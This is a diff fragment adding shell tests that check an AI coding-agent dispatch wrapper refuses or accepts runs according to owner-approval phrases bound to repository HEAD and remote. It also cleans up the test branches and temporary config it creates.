+    && ! git -C "$SVC" rev-parse --verify --quiet refs/heads/opencode/t-consume-fail >/dev/null 2>&1; then
+  echo "ok: risk-consume-failure-restores-and-deletes-created-branch"; PASS=$((PASS+1))
+else
+  echo "NOT OK: consume-fail rc=$cf_rc stub=[$(cat "$STUB_LOG")] branch=[$(cur "$SVC")] ticket-branch-exists=$(git -C "$SVC" rev-parse --verify --quiet refs/heads/opencode/t-consume-fail >/dev/null 2>&1 && echo yes || echo no) stderr:"; cat "$TMP/consume-fail.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+rm -rf "$TMP/state/approvals.tsv"
+git -C "$SVC" checkout -q main 2>/dev/null || true
+git -C "$SVC" branch -D opencode/t-consume-fail >/dev/null 2>&1 || true
+# ADR-017 head-moved: approval bound to H1, repo moves to H2 before
+# dispatch -> verify refuses (phrase binds H2 now) die 64 pre-spawn.
+_head_h1="$(git -C "$SVC" rev-parse HEAD)"
+STUB_OC_BODY="owner approval: $(oc_phrase_of t-risk-moved "$_high_hash" "$_head_h1")"; export STUB_OC_BODY
+printf 'moved\n' >"$SVC/moved-head.txt"
+git -C "$SVC" add moved-head.txt && git -C "$SVC" commit -qm "move head for s5 test" >/dev/null 2>&1 || true
+: >"$STUB_LOG"
+moved_rc=0
+OPENCODE_BIN="$TMP/stub-opencode.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+    bash "$EXEC" --lane plan --ticket t-risk-moved --dir "$SVC" --task-class planning \
+    --owner-confirmation "org/svc-a#44" -- "$_high_brief" >/dev/null 2>"$TMP/risk-moved.err" || moved_rc=$?
+STUB_OC_BODY=""; export STUB_OC_BODY
+if [ "$moved_rc" -eq 64 ] && [ ! -s "$STUB_LOG" ] && grep -qF "missing required approval phrase" "$TMP/risk-moved.err"; then
+  echo "ok: risk-head-moved-refuses-64-pre-spawn"; PASS=$((PASS+1))
+else
+  echo "NOT OK: risk-moved rc=$moved_rc stub=[$(cat "$STUB_LOG")] stderr:"; cat "$TMP/risk-moved.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$SVC" reset -q --hard "$_head_h1" 2>/dev/null || true
+git -C "$SVC" checkout -q main 2>/dev/null || true
+git -C "$SVC" branch -D opencode/t-risk-moved >/dev/null 2>&1 || true
+# ADR-017 remote-less: dir whose origin yields no owner/repo key
+# (relative single-segment remote). Full comment URL accepted
+# (repo check waived, head binds); shorthand refused die 64.
+NOORIGIN="$TMP/svc-noorigin"
+cp "$TMP/scripts/workspace.conf" "$TMP/state/workspace.conf.pre-s5"
+printf '%s\n' 'svc-noorigin|bare.git' >>"$TMP/scripts/workspace.conf"
+mkdir -p "$NOORIGIN"
+git init -q -b main "$NOORIGIN"
+git -C "$NOORIGIN" config user.email "test@example.com"
+git -C "$NOORIGIN" config user.name "test"
+printf 'bare.git/\n' >"$NOORIGIN/.gitignore"
+printf 'x\n' >"$NOORIGIN/file.txt"
+git -C "$NOORIGIN" add -A && git -C "$NOORIGIN" commit -qm init >/dev/null 2>&1 || true
+git init -q --bare "$NOORIGIN/bare.git"
+git -C "$NOORIGIN" remote add origin bare.git
+git -C "$NOORIGIN" push -q origin main >/dev/null 2>&1 || true
+_noorigin_head="$(git -C "$NOORIGIN" rev-parse HEAD)"
+_rl_brief="plan remote-less check"
+_rl_hash="$(printf '%s' "$_rl_brief" | sha256sum | awk '{print $1}')"
+STUB_OC_BODY="owner approval: $(oc_phrase_of t-remote-less "$_rl_hash" "$_noorigin_head")"; export STUB_OC_BODY
+: >"$STUB_LOG"
+rl_rc=0
+OPENCODE_BIN="$TMP/stub-opencode.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+    bash "$EXEC" --lane plan --ticket t-remote-less --dir "$NOORIGIN" --task-class planning \
+    --owner-confirmation "https://github.com/org/svc-a/issues/42#issuecomment-77" -- "$_rl_brief" >/dev/null 2>"$TMP/remote-less.err" || rl_rc=$?
+STUB_OC_BODY=""; export STUB_OC_BODY
+if [ "$rl_rc" -eq 0 ] && [ -s "$STUB_LOG" ]; then
+  echo "ok: remote-less-full-url-accepted"; PASS=$((PASS+1))
+else
+  echo "NOT OK: remote-less full-url rc=$rl_rc (want 0) stub=[$(cat "$STUB_LOG")] stderr:"; cat "$TMP/remote-less.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$NOORIGIN" checkout -q main 2>/dev/null || true
+git -C "$NOORIGIN" branch -D opencode/t-remote-less >/dev/null 2>&1 || true
+STUB_OC_BODY="owner approval: $(oc_phrase_of t-remote-less2 "$_rl_hash" "$_noorigin_head")"; export STUB_OC_BODY
+: >"$STUB_LOG"
+rl2_rc=0
+OPENCODE_BIN="$TMP/stub-opencode.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+    bash "$EXEC" --lane plan --ticket t-remote-less2 --dir "$NOORIGIN" --task-class planning \
+    --owner-confirmation "org/svc-a#42" -- "$_rl_brief" >/dev/null 2>"$TMP/remote-less2.err" || rl2_rc=$?
+STUB_OC_BODY=""; export STUB_OC_BODY
+if [ "$rl2_rc" -eq 64 ] && [ ! -s "$STUB_LOG" ] && grep -qF "shorthand" "$TMP/remote-less2.err" && grep -qF "remote-less" "$TMP/remote-less2.err"; then
+  echo "ok: remote-less-shorthand-refused-64-pre-spawn"; PASS=$((PASS+1))
+else
+  echo "NOT OK: remote-less shorthand rc=$rl2_rc stub=[$(cat "$STUB_LOG")] stderr:"; cat "$TMP/remote-less2.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$NOORIGIN" checkout -q main 2>/dev/null || true
+git -C "$NOORIGIN" branch -D opencode/t-remote-less2 >/dev/null 2>&1 || true
+mv "$TMP/state/workspace.conf.pre-s5" "$TMP/scripts/workspace.conf"
 : >"$STUB_LOG"
 run_exec "risk-low-clean" --lane plan --ticket t-risk-low --dir "$SVC" --task-class planning -- "plan clean risk check"
 _col12_low="$(awk -F'\t' '$7=="t-risk-low" {c=$12} END{print c}' "$TMP/state/dispatch-log.tsv")"
